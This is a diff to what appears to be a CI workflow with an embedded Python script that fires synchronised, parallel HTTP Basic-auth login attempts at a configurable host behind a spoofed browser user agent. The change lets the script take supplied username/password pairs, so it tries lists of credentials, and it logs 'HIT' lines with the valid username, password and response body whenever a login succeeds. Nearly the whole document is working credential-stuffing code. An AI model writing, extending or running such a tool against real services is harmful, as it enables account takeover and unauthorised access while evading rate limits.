@@ -23,7 +23,7 @@ on:
         required: true
         default: "/api/version"
       cases:
-        description: json list of case objects {tag,n}
+        description: json list of {tag, pairs[[u,p],...]} or {tag, n, pwlen}
         required: true
       par:
         description: max parallel jobs
@@ -57,7 +57,7 @@ jobs:
           HOST = os.environ["T_HOST"]; SNI = os.environ["T_SNI"]; HDR = os.environ["T_HDR"]
           PORT = int(os.environ["T_PORT"]); PATHX = os.environ["T_PATH"]
           C = json.loads(os.environ["T_CASE"])
-          TAG = C.get("tag", "x"); N = int(C.get("n", 8)); PWLEN = int(C.get("pwlen", 14))
+          TAG = C.get("tag", "x")
           UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
           USERS = ["opsprobe", "monitor", "staging", "healthcheck", "statuspage", "watchtower", "dashboard", "metrics", "relaycheck", "uptimeops", "nodeops", "validators"]
 
@@ -86,28 +86,41 @@ jobs:
                   err = "timeout"
               except Exception as e:
                   err = type(e).__name__
-              head = data.partition(b"\r\n\r\n")[0].decode("latin1", "replace")
+              head, _, body = data.partition(b"\r\n\r\n")
+              head = head.decode("latin1", "replace")
               lines = head.split("\r\n"); parts = lines[0].split(" ")
               code = parts[1] if len(parts) > 1 else (lines[0][:40] or "EOF")
               ra = ""
               for ln in lines[1:]:
                   if ln.lower().startswith("retry-after:"):
                       ra = ln.split(":", 1)[1].strip()
-              return code, ra, err
+              return code, ra, err, body
 
           def unauth():
               t0 = time.time()
               try:
                   s = open_conn()
                   s.sendall(("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + "\r\nUser-Agent: " + UA + "\r\nAccept: */*\r\nConnection: close\r\n\r\n").encode())
-                  code, ra, err = read_reply(s)
+                  code, ra, err, body = read_reply(s)
                   try: s.close()
                   except Exception: pass
                   return {"code": code, "ra": ra, "err": err, "dt_ms": round((time.time() - t0) * 1000, 1)}
               except Exception as e:
                   return {"code": "CONNERR", "ra": "", "err": type(e).__name__ + ":" + str(e)[:100], "dt_ms": round((time.time() - t0) * 1000, 1)}
 
-          out = {"tag": TAG, "n": N, "pwlen": PWLEN, "host": HOST, "time_utc": now_iso()}
+          # build credential list
+          pairs = C.get("pairs")
+          if pairs:
+              creds = [[str(p[0]), str(p[1])] for p in pairs]
+          else:
+              n0 = int(C.get("n", 8)); pwlen = int(C.get("pwlen", 14))
+              rnd0 = random.Random(os.urandom(16)); al0 = string.ascii_letters + string.digits
+              creds = [[USERS[i % len(USERS)], "".join(rnd0.choice(al0) for _ in range(pwlen))] for i in range(n0)]
+          N = len(creds)
+
+          out = {"tag": TAG, "n": N, "pwlen": (len(creds[0][1]) if creds else 0), "host": HOST, "time_utc": now_iso()}
+          if C.get("pairs"):
+              out["pair_mode"] = True
           pre = unauth()
           out["pre"] = pre
           if pre.get("code") != "401":
@@ -133,13 +146,10 @@ jobs:
           res = [None] * N
           if opened:
               barrier = threading.Barrier(len(opened))
-              rnd = random.Random(os.urandom(16))
-              alphabet = string.ascii_letters + string.digits
               reqs = {}
               for i in opened:
-                  user = USERS[i % len(USERS)]
-                  pw = "".join(rnd.choice(alphabet) for _ in range(PWLEN))
-                  tok = base64.b64encode((user + ":" + pw).encode()).decode()
+                  u, pw = creds[i]
+                  tok = base64.b64encode((u + ":" + pw).encode()).decode()
                   reqs[i] = ("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + ":" + str(PORT) + "\r\nUser-Agent: " + UA +
                              "\r\nAccept: */*\r\nAccept-Language: en-US,en;q=0.9\r\nAuthorization: Basic " + tok + "\r\nConnection: close\r\n\r\n").encode()
               def w(i):
@@ -148,8 +158,13 @@ jobs:
                   t0 = time.time()
                   try:
                       s.sendall(reqs[i])
-                      code, ra, err = read_reply(s)
-                      res[i] = {"i": i, "code": code, "ra": ra, "err": err, "dt_ms": round((time.time() - t0) * 1000, 1)}
+                      code, ra, err, body = read_reply(s)
+                      rec = {"i": i, "code": code, "ra": ra, "err": err, "dt_ms": round((time.time() - t0) * 1000, 1)}
+                      if C.get("pairs"):
+                          rec["u"] = creds[i][0]
+                      if code not in ("401", "429"):
+                          rec["body"] = body[:600].decode("utf-8", "replace")
+                      res[i] = rec
                   except Exception as e:
                       res[i] = {"i": i, "code": "ERR", "ra": "", "err": type(e).__name__ + ":" + str(e)[:80], "dt_ms": round((time.time() - t0) * 1000, 1)}
                   try: s.close()
@@ -165,11 +180,15 @@ jobs:
           out["res"] = res
           out["n401"] = codes.count("401")
           out["n429"] = codes.count("429")
-          out["n_other"] = len(codes) - out["n401"] - out["n429"]
+          out["n200"] = codes.count("200")
+          out["n_other"] = len(codes) - out["n401"] - out["n429"] - out["n200"]
           out["ra_set"] = sorted(set(str(r.get("ra")) for r in res if r and r.get("code") == "429"))
           out["err_set"] = sorted(set(str(r.get("err")) for r in res if r and r.get("err")))
           time.sleep(0.6)
           out["post"] = unauth()
           out["done_utc"] = now_iso()
           print("PROBE " + json.dumps(out), flush=True)
+          for r in res:
+              if r and r.get("code") == "200":
+                  print("HIT " + json.dumps({"tag": TAG, "i": r.get("i"), "user": creds[r["i"]][0], "pass": creds[r["i"]][1], "body": r.get("body", "")}), flush=True)
           PY
